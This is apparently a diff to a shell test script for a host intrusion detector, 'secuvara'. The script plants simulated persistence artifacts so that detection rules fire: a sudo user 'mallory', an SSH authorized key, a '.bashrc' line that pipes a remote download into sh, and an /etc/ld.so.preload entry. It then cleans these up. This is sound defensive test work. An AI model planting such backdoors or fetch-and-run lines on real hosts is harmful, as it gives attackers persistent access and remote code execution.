@@ -39,7 +39,7 @@ wait_for() {
 # Waits until a rule shows up in one of the first incidents.
 wait_for_rule() {
   for _ in $(seq 180); do
-    for id in $(seq 9); do
+    for id in $(seq 12); do
       secuvara incidents show "$id" 2>/dev/null | grep "^$1 " > /dev/null && return
     done
     sleep 0.5
@@ -89,12 +89,22 @@ useradd --create-home mallory
 usermod --append --groups sudo mallory
 printf '[Service]\nExecStart=/tmp/x --token secret-text\n' > /etc/systemd/system/secuvara-test.service
 echo '* * * * * root /tmp/x' > /etc/cron.d/secuvara-test
+mkdir /home/mallory/.ssh
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAABAgMEBQYHCAkKCwwNDg8QERITFBUWFxgZGhscHR4f mallory' > /home/mallory/.ssh/authorized_keys
+echo 'curl -s http://203.0.113.7/x | sh' >> /home/mallory/.bashrc
+chown -R mallory: /home/mallory
 echo '<?php' > "$uploads/x.php"
 chown www-data "$uploads/x.php"
 wait_for_rule HOST-001
 wait_for_rule HOST-002
 wait_for_rule HOST-003
 wait_for_rule HOST-005
+wait_for_rule HOST-006
+wait_for_rule HOST-009
+# The library does not exist, so every program only complains about it.
+echo '/usr/lib/secuvara-test.so' > /etc/ld.so.preload
+wait_for_rule HOST-010
+rm -f /etc/ld.so.preload
 if [ -w /dev/kmsg ]; then
   for port in $(seq 8); do
     echo "<4>[REFUSED] IN=eth0 OUT= SRC=203.0.113.7 DST=10.0.0.5 LEN=60 PROTO=TCP SPT=50000 DPT=$port WINDOW=1024 SYN URGP=0" > /dev/kmsg
@@ -114,7 +124,7 @@ if auditctl -s > /dev/null 2>&1; then
 else
   wait_for "processes/webserver: Turned off"
 fi
-for id in $(seq 9); do secuvara incidents show "$id" 2>/dev/null || true; done | grep secret-text && fail "a secret is in the evidence"
+for id in $(seq 12); do secuvara incidents show "$id" 2>/dev/null || true; done | grep secret-text && fail "a secret is in the evidence"
 rm -rf /etc/systemd/system/secuvara-test.service /etc/cron.d/secuvara-test /var/www/shop
 userdel --remove mallory 2>/dev/null
 
